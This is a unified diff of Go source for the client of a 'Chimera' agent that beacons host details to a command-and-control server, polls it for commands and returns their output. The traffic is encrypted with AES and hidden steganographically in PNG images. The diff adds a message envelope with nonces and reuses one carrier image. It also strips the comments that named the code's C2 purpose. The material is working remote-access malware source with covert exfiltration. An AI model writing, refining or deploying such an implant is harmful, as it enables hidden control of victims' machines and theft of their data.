@@ -1,11 +1,9 @@
-// Package client provides the HTTP transport layer for the Chimera agent.
-//
-// All communication with the C2 server uses PNG images carrying
-// steganographic payloads encrypted with AES-256-GCM.
 package client
 
 import (
 	"bytes"
+	"crypto/rand"
+	"encoding/hex"
 	"encoding/json"
 	"fmt"
 	"image"
@@ -18,43 +16,99 @@ import (
 	"chimera-agent/stego"
 )
 
-// Config holds the agent client configuration.
 type Config struct {
 	ServerURL   string
 	AgentID     string
-	Key         []byte // AES-256 key
+	Key         []byte
 	BeaconSleep time.Duration
 	HTTPClient  *http.Client
 }
 
-// Client communicates with the Chimera C2 server.
 type Client struct {
-	cfg Config
+	cfg     Config
+	carrier *image.NRGBA
 }
 
-// New creates a new C2 client.
 func New(cfg Config) *Client {
 	if cfg.HTTPClient == nil {
 		cfg.HTTPClient = &http.Client{Timeout: 30 * time.Second}
 	}
-	return &Client{cfg: cfg}
+	c := &Client{cfg: cfg}
+	c.carrier = generateCarrier()
+	return c
 }
 
-// Beacon sends a heartbeat to the C2 server.
+type envelope struct {
+	Version     int            `json:"v"`
+	Type        string         `json:"type"`
+	TimestampMs int64          `json:"ts"`
+	Nonce       string         `json:"nonce"`
+	Payload     map[string]any `json:"payload"`
+}
+
+func newEnvelope(msgType string, payload map[string]any) *envelope {
+	nonce := make([]byte, 16)
+	rand.Read(nonce)
+	return &envelope{
+		Version:     1,
+		Type:        msgType,
+		TimestampMs: time.Now().UnixMilli(),
+		Nonce:       hex.EncodeToString(nonce),
+		Payload:     payload,
+	}
+}
+
+func (e *envelope) toBytes() []byte {
+	data, _ := json.Marshal(e)
+	return data
+}
+
+func parseTaskEnvelope(data []byte) (*Task, error) {
+	var raw map[string]json.RawMessage
+	if err := json.Unmarshal(data, &raw); err != nil {
+		var task Task
+		if err2 := json.Unmarshal(data, &task); err2 != nil {
+			return nil, fmt.Errorf("parse task: %w", err2)
+		}
+		return &task, nil
+	}
+
+	if _, hasVersion := raw["v"]; hasVersion {
+		var env envelope
+		if err := json.Unmarshal(data, &env); err != nil {
+			return nil, fmt.Errorf("parse envelope: %w", err)
+		}
+		payloadBytes, err := json.Marshal(env.Payload)
+		if err != nil {
+			return nil, fmt.Errorf("marshal payload: %w", err)
+		}
+		var task Task
+		if err := json.Unmarshal(payloadBytes, &task); err != nil {
+			return nil, fmt.Errorf("parse task payload: %w", err)
+		}
+		return &task, nil
+	}
+
+	var task Task
+	if err := json.Unmarshal(data, &task); err != nil {
+		return nil, fmt.Errorf("parse legacy task: %w", err)
+	}
+	return &task, nil
+}
+
 func (c *Client) Beacon(hostname, osInfo string) error {
-	payload, _ := json.Marshal(map[string]string{
+	env := newEnvelope("beacon", map[string]any{
 		"id":       c.cfg.AgentID,
 		"hostname": hostname,
 		"os":       osInfo,
 	})
 
-	encrypted, err := agentcrypto.Encrypt(payload, c.cfg.Key)
+	encrypted, err := agentcrypto.Encrypt(env.toBytes(), c.cfg.Key)
 	if err != nil {
 		return fmt.Errorf("beacon encrypt: %w", err)
 	}
 
-	carrier := generateCarrier()
-	stegoImg, err := stego.Embed(carrier, encrypted)
+	stegoImg, err := stego.Embed(c.getCarrier(), encrypted)
 	if err != nil {
 		return fmt.Errorf("beacon embed: %w", err)
 	}
@@ -81,14 +135,11 @@ func (c *Client) Beacon(hostname, osInfo string) error {
 	return nil
 }
 
-// Task represents a command from the C2 server.
 type Task struct {
 	CmdID   int    `json:"cmd_id"`
 	Command string `json:"command"`
 }
 
-// FetchTask polls the server for a pending command.
-// Returns nil if no task is available.
 func (c *Client) FetchTask() (*Task, error) {
 	resp, err := c.cfg.HTTPClient.Get(
 		c.cfg.ServerURL + "/task/" + c.cfg.AgentID,
@@ -99,13 +150,12 @@ func (c *Client) FetchTask() (*Task, error) {
 	defer resp.Body.Close()
 
 	if resp.StatusCode == http.StatusNoContent {
-		return nil, nil // no pending task
+		return nil, nil
 	}
 	if resp.StatusCode != http.StatusOK {
 		return nil, fmt.Errorf("fetch task: status %d", resp.StatusCode)
 	}
 
-	// Decode stego PNG
 	img, err := stego.DecodePNG(resp.Body)
 	if err != nil {
 		return nil, fmt.Errorf("fetch task decode png: %w", err)
@@ -121,27 +171,21 @@ func (c *Client) FetchTask() (*Task, error) {
 		return nil, fmt.Errorf("fetch task decrypt: %w", err)
 	}
 
-	var task Task
-	if err := json.Unmarshal(decrypted, &task); err != nil {
-		return nil, fmt.Errorf("fetch task unmarshal: %w", err)
-	}
-	return &task, nil
+	return parseTaskEnvelope(decrypted)
 }
 
-// SendResult sends command output back to the server.
 func (c *Client) SendResult(cmdID int, output string) error {
-	payload, _ := json.Marshal(map[string]interface{}{
+	env := newEnvelope("result", map[string]any{
 		"cmd_id": cmdID,
 		"output": output,
 	})
 
-	encrypted, err := agentcrypto.Encrypt(payload, c.cfg.Key)
+	encrypted, err := agentcrypto.Encrypt(env.toBytes(), c.cfg.Key)
 	if err != nil {
 		return fmt.Errorf("result encrypt: %w", err)
 	}
 
-	carrier := generateCarrier()
-	stegoImg, err := stego.Embed(carrier, encrypted)
+	stegoImg, err := stego.Embed(c.getCarrier(), encrypted)
 	if err != nil {
 		return fmt.Errorf("result embed: %w", err)
 	}
@@ -168,7 +212,13 @@ func (c *Client) SendResult(cmdID int, output string) error {
 	return nil
 }
 
-// generateCarrier creates a 512x512 gradient image for use as a carrier.
+func (c *Client) getCarrier() *image.NRGBA {
+	bounds := c.carrier.Bounds()
+	cp := image.NewNRGBA(bounds)
+	copy(cp.Pix, c.carrier.Pix)
+	return cp
+}
+
 func generateCarrier() *image.NRGBA {
 	const size = 512
 	img := image.NewNRGBA(image.Rect(0, 0, size, size))
